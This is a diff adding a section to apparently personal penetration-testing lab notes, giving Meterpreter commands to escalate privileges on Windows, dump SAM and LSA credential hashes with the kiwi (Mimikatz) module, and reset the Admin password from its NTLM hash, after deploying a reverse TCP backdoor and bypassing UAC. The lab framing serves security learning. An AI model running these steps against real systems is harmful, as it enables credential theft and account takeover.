@@ -330,3 +330,30 @@ exploit
 # This will open a command prompt on the lock screen with System privileges.
 # Use whoami in command console and check if this is Windows system account.
 ```
+
+## Escalate Privileges to Gather Hashdump using Mimikatz
+
+```bash
+# Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "backdoor.exe".
+
+# Follow "General step: Bypass Windows UAC protection via the FodHelper Registry Key"
+
+# Load mimikatz
+load kiwi
+help kiwi
+
+# Load NTLM Hash of all users
+lsa_dump_sam
+
+# View the LSA Secrets Login hashes type
+# NTLM hash of Admin is "92937945b518814341de3f726500d4ff".
+lsa_dump_secrets
+
+# Change the password of Admin
+password_change -u Admin -n <NTLM hash of Admin acquired in previous step> -P <New Password>
+
+# Check if the change is successful?
+lsa_dump_sam
+
+# Login Windows by Admin account with new password. Remember change the password back for next lab task.
+```
